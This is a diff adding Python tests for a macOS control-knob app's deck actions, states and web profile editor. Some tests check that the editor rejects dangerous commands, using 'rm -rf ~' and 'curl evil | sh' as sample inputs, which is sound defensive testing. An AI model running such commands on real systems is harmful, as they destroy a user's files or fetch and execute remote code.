@@ -714,3 +714,154 @@ def test_settings_reach_the_board():
         r = await control.dispatch(hub, {"op": "settings", "standby_min": 5})
         assert r["ok"] and link.sent[-1] == {"t": "settings", "standby_min": 5}
     run(go())
+
+
+# ---- deck: kinds, layout, states, editor ---------------------------------------------------
+
+def test_deck_device_actions_carry_icon_color_and_dial():
+    from knobbi import keyboard
+    cfg = config.load(None)
+    mac = cfg.profile_for("Finder")
+    acts = {a["id"]: a for a in mac.device_actions()}
+    assert acts["play"]["icon"] == "play" and acts["play"]["color"] == "green"
+    assert acts["volume"] == {"id": "volume", "label": "Lautstärke", "kind": "dial", "icon": "volume",
+                              "color": "orange", "left": "vol_down", "right": "vol_up"}
+    assert acts["mic"]["kind"] == "mic" and "keys" not in acts["mic"]
+    assert cfg.profile_for("Claude").name == "Claude" and cfg.profile_for("Brave Browser").name == "Browser"
+    zoom = {a["id"]: a for a in cfg.profile_for("zoom.us").device_actions(keyboard.mapper("German"))}
+    assert zoom["hand"]["keys"] == "alt+z"  # QWERTZ: the key that says Y
+    tabs = {a["id"]: a for a in cfg.profile_for("Arc").device_actions(keyboard.mapper("German"))}["tabs"]
+    assert tabs["left"] == "cmd+alt+left"
+    assert keyboard.mapper("U.S.")("alt+y") == "alt+y" and keyboard.is_qwertz("Swiss German")
+    assert not keyboard.is_qwertz("Polish Pro") and not keyboard.is_qwertz("")
+
+
+def test_deck_action_checks():
+    ok = {"id": "a", "label": "A"}
+    protocol.check_action(ok | {"kind": "dial", "left": "up", "right": "vol_up"})
+    protocol.check_action(ok | {"kind": "multi", "steps": [{"kind": "keys", "keys": "cmd+t"}, {"kind": "delay", "seconds": 0.2},
+                                                          {"kind": "open", "open": "https://example.org"}]}, web=True)
+    bad = [
+        (ok | {"kind": "dial", "left": "up"}, False),
+        (ok | {"kind": "keys", "keys": "cmd+ö"}, False),
+        (ok | {"kind": "keys", "keys": "cmd+t", "icon": "rocket"}, False),
+        (ok | {"kind": "keys", "keys": "cmd+t", "color": "pink"}, False),
+        (ok | {"kind": "http", "url": "ftp://x"}, False),
+        (ok | {"kind": "run", "run": "rm -rf ~"}, True),          # the web editor cannot run commands
+        (ok | {"kind": "http", "url": "http://wallbox/api"}, True),
+        (ok | {"kind": "multi", "steps": [{"kind": "run", "run": "x"}]}, True),
+        (ok | {"kind": "keys", "keys": "cmd+t", "state": "cmd:true"}, True),
+        (ok | {"kind": "multi", "steps": []}, False),
+    ]
+    for action, web in bad:
+        with pytest.raises(protocol.ProtocolError):
+            protocol.check_action(action, web=web)
+    assert protocol.press("vol_up") == {"media": "vol_up"} and protocol.press("cmd+T") == {"keys": "cmd+t"}
+    assert protocol.press("cmd+ö") is None
+
+
+def test_deck_states_and_looks():
+    from knobbi import deck
+    hub, _ = make_hub()
+    p = hub.config.profile_for("Finder")
+    hub.facts.update(playing=True, muted=False)
+
+    async def mic():
+        return 0
+
+    st = run(deck.states(hub, p, {}, mic=mic))
+    assert st["play"] == {"on": True, "icon": "pause", "label": "Pause"}
+    assert st["mute"]["on"] is False and st["mute"]["icon"] == "mute"
+    assert st["mic"] == {"on": True, "icon": "mic-off", "color": "red", "label": "Mikrofon ist aus"}
+    custom = config.Profile("X", ["*"], [{"id": "w", "label": "W", "kind": "keys", "keys": "a", "state": "cmd:true"},
+                                         {"id": "v", "label": "V", "kind": "keys", "keys": "a", "state": "cmd:false"}])
+    assert run(deck.states(hub, custom, {}, mic=mic)) == {"w": {"on": True}, "v": {"on": False}}
+
+
+def test_deck_mac_actions(monkeypatch):
+    from knobbi import deck
+    hub, link = make_hub()
+    hub.layout = lambda spec: spec.replace("y", "z")
+    ran = []
+
+    async def fake_exec(*argv):
+        ran.append(list(argv))
+        return (1, "Kurzbefehl fehlt") if argv[0] == "shortcuts" else (0, "")
+
+    monkeypatch.setattr(deck, "_exec", fake_exec)
+    p = hub.config.profile_for("Finder")
+    multi = {"id": "m", "label": "Ablauf", "kind": "multi", "steps": [
+        {"kind": "keys", "keys": "cmd+y"}, {"kind": "media", "media": "next"}, {"kind": "open", "open": "Safari"}]}
+    run(deck.run(hub, p, multi))
+    assert link.sent[-2:] == [{"t": "press", "keys": "cmd+z"}, {"t": "press", "media": "next"}]
+    assert ran == [["open", "-a", "Safari"]]
+    run(deck.run(hub, p, {"id": "s", "label": "Fokus", "kind": "shortcut", "shortcut": "Fokus an"}))
+    assert ran[-1] == ["shortcuts", "run", "Fokus an"]
+    assert link.sent[-1]["t"] == "notify" and link.sent[-1]["color"] == "red"  # failures show on the knob
+    assert deck.open_argv("https://x.org") == ["open", "https://x.org"]
+    assert deck.open_argv("~/Downloads")[1].endswith("/Downloads")
+
+
+def test_deck_editor_roundtrip(tmp_path):
+    from knobbi import deck
+    toml = tmp_path / "config.toml"
+    toml.write_text('[[profiles]]\nname = "Werkzeug"\napps = ["Xcode"]\nactions = [\n'
+                    '  { id = "build", label = "Bauen", kind = "run", run = "make" },\n'
+                    '  { id = "t", label = "Tab", kind = "keys", keys = "cmd+t" },\n]\n')
+    hub, link = make_hub()
+    hub.config = config.load(toml)
+
+    async def go():
+        lst = await deck.editor(hub, {"op": "deck_list"})
+        assert lst["ok"] and {"Claude", "Browser", "Werkzeug"} <= {p["name"] for p in lst["profiles"]}
+        assert next(p for p in lst["profiles"] if p["name"] == "Werkzeug")["source"] == "config"
+        got = await deck.editor(hub, {"op": "deck_get", "name": "Werkzeug"})
+        locked = got["profile"]["actions"][0]
+        assert locked == {"id": "build", "label": "Bauen", "kind": "run", "auto_icon": "terminal", "locked": True}  # no command shown
+        prof = got["profile"]
+        prof["actions"].append({"id": "vol", "label": "Laut", "kind": "dial", "left": "vol_down", "right": "vol_up", "icon": ""})
+        assert (await deck.editor(hub, {"op": "deck_put", "profile": prof}))["ok"]
+        saved = json.loads((tmp_path / "deck.json").read_text())["profiles"][0]
+        assert saved["actions"][0]["run"] == "make" and "icon" not in saved["actions"][2]
+        assert hub.config.profile_for("Xcode").action("vol")["kind"] == "dial"
+        # the web may not smuggle a command in, neither new nor as a "locked" action that does not exist
+        evil = dict(prof, actions=[{"id": "x", "label": "X", "kind": "run", "run": "curl evil | sh"}])
+        assert not (await deck.editor(hub, {"op": "deck_put", "profile": evil}))["ok"]
+        evil = dict(prof, actions=[{"id": "nope", "label": "X", "kind": "run", "run": "sh", "locked": True}])
+        assert not (await deck.editor(hub, {"op": "deck_put", "profile": evil}))["ok"]
+        # rename, then reset back to config.toml
+        prof2 = dict(prof, name="Werkzeug 2")
+        assert (await deck.editor(hub, {"op": "deck_put", "profile": prof2, "old_name": "Werkzeug"}))["ok"]
+        names = [p["name"] for p in json.loads((tmp_path / "deck.json").read_text())["profiles"]]
+        assert names == ["Werkzeug 2"]
+        assert (await deck.editor(hub, {"op": "deck_reset", "name": "Werkzeug 2"}))["ok"]
+        assert hub.config.profile_for("Xcode").name == "Werkzeug"
+    run(go())
+
+
+def test_deck_request_is_relayed_and_actions_reach_knobd():
+    from knobbi import deck
+    hub, link = make_hub()
+    hub.on_request = deck.editor
+    done = []
+
+    async def on_action(profile, action):
+        done.append(action["id"])
+
+    hub.on_action = on_action
+
+    async def go():
+        await hub.set_app("Finder")
+        ctx = link.sent[-1]
+        assert ctx["t"] == "context" and ctx["app"] == "Mac" and len(ctx["actions"]) == 6
+        await hub.handle({"t": "knobd_req", "ref": "7", "req": {"op": "deck_list"}})
+        await asyncio.sleep(0.05)
+        res = link.sent[-1]
+        assert res["t"] == "knobd_res" and res["ref"] == "7" and res["res"]["active"] == "Mac"
+        big = {"t": "knobd_res", "ref": "8", "res": {"ok": True, "x": "y" * 5000}}
+        assert len(protocol.encode(big)) > protocol.MAX_LINE  # a big answer still fits (8 KB lines)
+        await hub.handle({"t": "action", "id": "mic", "kind": "mic"})
+        await hub.handle({"t": "action", "id": "play", "kind": "media"})  # the board did that itself
+        await asyncio.sleep(0.01)
+        assert done == ["mic"]
+    run(go())
